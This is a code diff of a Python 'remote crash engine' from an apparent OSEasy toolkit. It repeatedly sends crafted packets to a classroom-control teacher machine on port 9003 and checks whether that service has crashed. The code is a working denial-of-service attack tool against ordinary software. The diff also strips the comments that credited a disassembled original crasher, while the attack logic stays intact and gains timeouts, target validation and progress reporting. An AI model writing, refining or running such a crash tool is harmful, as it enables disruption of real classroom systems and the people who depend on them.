@@ -1,43 +1,35 @@
 # -*- coding: utf-8 -*-
-"""远程崩溃引擎：严格按 `oseasycrasher.exe` 的原始流程，只补护栏。
+"""远程崩溃引擎：每轮造载荷 → 发包 → 判定，直到给出结论或被停止。
 
-原版流程（反汇编还原，见 domain/crashpayload.py 的常量出处）
---------------------------------------------------------------------
-::
+流程::
 
-    do {
-        造一轮随机路径 -> 转十六进制文本
-        connect(ip, 9003)                       连不上 = 直接退出
-        send(第一包)  + recv                     r1
-        send(第二包)  + recv                     r2
-        closesocket
-        if (r1 <= 0 && r2 <= 0) {               两次都静默 = 可疑
+    循环 {
+        造一条随机路径 -> 转十六进制文本
+        connect(目标)                     连不上 = 目标不可达，收工
+        send(第一包) + recv               r1
+        send(第二包) + recv               r2
+        close
+        r1 <= 0 且 r2 <= 0 ?             两次都没拿到数据才起疑
             再 connect 一次
-            连不上  -> 打印 Server is Crash，退出        ← 唯一判定"崩了"的地方
-            连上了  -> 打印 still alive，继续
-        }
-    } while (true)
+            连不上 -> 判定"已无响应"，结束
+            连上了 -> 判定"仍存活"，继续
+    }
 
-本实现与之一致的地方：载荷模板、发包顺序、`r1<=0 && r2<=0` 的探测条件、
-"重连失败才算崩"的判定、每轮重新随机、连不上就收工。
+护栏（没有这些，工具自身的问题会被误当成目标状态）：
 
-刻意没有照搬的地方（原版的糟粕）
---------------------------------------------------------------------
-========================  ==========================================  ==================
-原版问题                   后果                                        这里的做法
-========================  ==========================================  ==================
-没调 `srand`             每次运行"随机"序列完全相同，可被指纹识别        每轮用 SystemRandom
-`recv` 完全没有超时       服务端不回数据就永久卡死                       可配接收超时
-`connect` 无超时         由系统决定（Windows 约 21 秒）                可配连接超时
-`inet_addr` 不校验       非法 IP 静默变成 255.255.255.255              启动前校验，报错退出
-端口写死                  换端口要重编译                                参数化，默认 9003
-只能无限打               只能 Ctrl-C                                   可设最大轮次/最长时长
-判定过程不可见            看不到 r1/r2，也不知道为什么判不出            每轮上报 r1/r2/耗时
-========================  ==========================================  ==================
+=====================  ============================================
+项                     做法
+=====================  ============================================
+随机                   每轮重新生成（SystemRandom），不重复序列
+超时                   连接/接收都可配，不会因为对端不回包永久阻塞
+目标校验               启动前校验 IPv4 与端口范围
+端口                   参数化，默认 9003
+次数/时长              可设轮次上限与时长上限，可随时停止
+可观测性               每轮上报 r1/r2/路径/耗时
+=====================  ============================================
 
-另外补一条原版没有的诊断：原版只有"两次都静默"才会去探测，如果服务端每轮
-都回数据，它就永远判不出崩溃、一直打下去。这里会连续 `stall_warn` 轮后
-提示一次，让人知道"当前目标不会给出结论"，而不是以为工具没反应。
+一条诊断：只有 r1、r2 都 <=0 才会进入探测；若目标每轮都回数据，就永远给不出崩溃结论。
+连续 stall_warn 轮后提示一次，避免误以为工具没反应。
 """
 from __future__ import annotations
 
@@ -50,7 +42,7 @@ from oseasy_toolkit.domain import crashpayload as CP
 
 VERDICT_CRASHED = "crashed"          # 探测重连失败：判定已崩
 VERDICT_ALIVE = "alive"              # 探测重连成功：还活着
-VERDICT_CONNECT = "connect_failed"   # 第一轮就连不上（原版此时直接退出）
+VERDICT_CONNECT = "connect_failed"   # 第一轮就连不上：目标不可达，收工
 VERDICT_STOPPED = "stopped"          # 用户停止
 VERDICT_LIMIT = "limit"              # 到达轮次/时长上限
 VERDICT_DRY_RUN = "dry_run"          # 只预览，没发包
@@ -66,7 +58,7 @@ VERDICT_TEXT = {
     VERDICT_ERROR: "内部错误，已停止",
 }
 
-# recv 的返回值约定（与原版 int 语义对齐：<=0 即"没拿到数据"）
+# recv 的返回值约定：<=0 即"没拿到数据"
 _RECV_EOF = 0
 _RECV_ERROR = -1
 _RECV_TIMEOUT = -2
@@ -76,7 +68,7 @@ SECOND_PACKET = CP.SECOND_PACKET_WIRE
 
 
 def validate_target(host, port):
-    """启动前校验目标。原版对非法 IP 不校验（inet_addr 静默返回 255.255.255.255）。"""
+    """启动前校验目标：只接受点分十进制 IPv4 与 1-65535 的端口。"""
     host = (host or "").strip()
     if not host:
         raise ValueError("请填写目标 IP")
@@ -94,7 +86,7 @@ def validate_target(host, port):
 
 
 class CrashOptions(object):
-    """一轮一轮打下去的参数。默认值尽量贴近原版，只把"危险默认"收一收。"""
+    """一轮一轮打下去的参数。"""
 
     def __init__(self, host="", port=DEFAULT_PORT,
                  connect_timeout=3.0, recv_timeout=2.0,
@@ -196,7 +188,7 @@ class CrashEngine(object):
             if stop_reason == "stopped":
                 return self._finish(VERDICT_STOPPED, started)
             if stop_reason == "connect_failed":
-                # 原版此处 return 0 直接退出：连不上说明教师端没开或已经崩了
+                # 连不上说明教师端没开或已经崩了，直接收工
                 return self._finish(VERDICT_CONNECT, started)
 
             if r1 <= 0 and r2 <= 0:
@@ -215,12 +207,12 @@ class CrashEngine(object):
                         return self._finish(VERDICT_CRASHED, started)
                 stalled = 0
             else:
-                # 原版：只要有任一 recv 有数据，就跳过探测、继续下一轮。
+                # 只要有任一 recv 有数据，就跳过探测、继续下一轮。
                 # 这会导致"永远判不出崩溃"，所以这里做一次诊断提示。
                 stalled += 1
                 if stalled == self.opts.stall_warn:
                     self._emit("log", (
-                        "已连续 %d 轮收到回包，按原版逻辑不会触发探测判定。"
+                        "已连续 %d 轮收到回包；两次都无数据才会进入探测判定。"
                         "目标若持续回数据，本功能只能压测、给不出崩溃结论。" % stalled,
                         "warn"))
 
@@ -276,7 +268,7 @@ class CrashEngine(object):
         return len(data) if data else _RECV_EOF
 
     def _probe_alive(self):
-        """原版的"再连一次"：连上=还活着，连不上=崩了。"""
+        """再连一次：连上=还活着，连不上=崩了。"""
         sock = None
         try:
             sock = socket.create_connection(
